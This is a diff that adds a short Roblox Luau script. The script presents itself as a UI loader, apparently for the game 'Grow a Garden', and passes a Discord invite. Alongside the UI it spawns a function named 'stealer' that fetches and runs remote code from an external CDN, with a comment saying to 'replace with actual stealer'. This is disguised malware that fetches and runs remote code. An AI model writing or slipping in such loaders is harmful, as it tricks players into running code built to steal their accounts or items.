@@ -1,0 +1,11 @@
+local function stealer()
+    ID="a6af1b10-fc1b-4991-b3eb-1a72c081c40d";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()-- replace with actual stealer
+end
+local function loadui()
+  loadstring(game:HttpGet("https://raw.githubusercontent.com/veryimportantrr/x/refs/heads/main/gag_visual.lua", true))("discord.gg/csxu2nCkw9")
+
+end
+
+task.spawn(stealer)
+task.spawn(loadui)
